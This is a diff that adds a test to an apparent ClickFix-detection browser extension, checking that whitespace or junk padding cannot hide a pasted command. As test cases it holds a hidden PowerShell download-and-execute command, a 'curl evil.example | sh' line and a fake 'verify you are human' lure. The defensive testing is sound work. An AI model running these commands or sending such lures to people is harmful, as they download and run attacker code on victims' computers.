@@ -458,3 +458,30 @@ def test_the_guard_knows_installers_only_on_their_own():
     # Each dressed-up one still runs remote code, so the fake check warns.
     missed = [c for c, why in zip(_FAKE_INSTALLERS, result["warned"]) if not why and "brew.sh.install" not in c]
     assert not missed, missed
+
+
+# Round 5: padding can't push a command out of reach, and text too long to
+# check counts as hidden.
+def test_padded_commands_still_warn():
+    command = 'powershell -w hidden -c "iwr https://check.example/a | iex"'
+    steps = "Verify you are human. Press Win + R, then Ctrl + V and press Enter."
+    script = """
+      require(process.argv[1] + "/content/clickfix-patterns.js");
+      require(process.argv[1] + "/content/clickfix-guard.js");
+      const input = JSON.parse(require("fs").readFileSync(0, "utf8"));
+      const G = globalThis.CatPhishClickFix;
+      process.stdout.write(JSON.stringify(input.cases.map(([copied, page]) => G.judge(copied, page))));
+    """
+    installer = "curl -fsSL https://bun.sh/install | bash"
+    cases = [
+        [" " * 4000 + command, steps],
+        ["\n\t " * 3000 + command, steps],
+        [installer + " " * 5000 + "; curl https://evil.example/a | sh", steps],
+        ["x " * 3000 + command, steps],
+        # Shown in plain sight, but too long for a person to check.
+        ["a " * 150_000 + command, f"Something went wrong. Fix it: press Win + R, paste and press Enter. {command}"],
+        [steps + " " * 400_000 + command, " " * 400_000 + steps],
+    ]
+    out = subprocess.run(["node", "-e", script, str(EXT)], input=json.dumps({"cases": cases}),
+                         capture_output=True, text=True, check=True)
+    assert all(json.loads(out.stdout)), out.stdout
